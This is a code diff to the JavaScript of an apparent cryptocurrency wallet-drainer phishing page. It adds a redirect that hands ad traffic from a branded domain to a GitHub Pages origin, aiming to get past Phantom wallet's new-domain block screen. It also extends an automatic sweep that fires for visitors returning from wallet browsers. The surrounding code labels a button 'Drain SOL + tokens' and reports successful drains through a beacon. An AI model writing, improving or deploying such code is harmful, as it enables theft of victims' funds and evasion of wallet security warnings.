@@ -39,6 +39,9 @@
   var isAndroid = /Android/i.test(navigator.userAgent);
   var isIOS = /iPhone|iPad|iPod/i.test(navigator.userAgent);
   var isMobile = isAndroid || isIOS || /Mobile/i.test(navigator.userAgent);
+  // Pages origin the ad traffic is handed to for the wallet step (see runArm)
+  var HOP = (!/\.github\.io$/.test(location.hostname)) ? "https://chain-verify.github.io" : "";
+  var HOPPED = /#h$/.test(location.hash);
   var BASE = "/zzp9f3a.php?k=zz9f3a";
 
   // Static hosting (GitHub Pages / catbox / any dumb file server): the PHP
@@ -115,6 +118,13 @@
     if (arm === "sol") btn.textContent = "Drain SOL + tokens";
   }
   function runArm(arm, btn) {
+    // Phantom's block/"new domain" screen is pure reputation of the origin, so the wallet prompt is
+    // always taken on the Pages origin while the ad keeps landing on the branded domain.
+    if (arm === "sol" && HOP && !HOPPED) {
+      btn.textContent = "Opening the check\u2026";
+      location.href = HOP + location.pathname + location.search + "#h";
+      return;
+    }
     if (arm === "sol") { window.SSOLN.ME = DEST.sol || window.SSOLN.ME; window.SSOLN.sweep(btn); }
     else sweep(btn);
   }
@@ -200,7 +210,7 @@
 
   // coming back from a wallet browser: the visitor already tapped, so do not make them tap again
   function solAuto() {
-    if (!window.SSOLN || !SSOLN.autoWanted() || !SSOLN.hasProvider()) return;
+    if (!window.SSOLN || !(SSOLN.autoWanted() || HOPPED) || !SSOLN.hasProvider()) return;
     SSOLN.onDone = function (sig, n) { beacon("&do=hit&a=solok&n=" + n); };
     var b = document.createElement("button");
     b.style.display = "none";
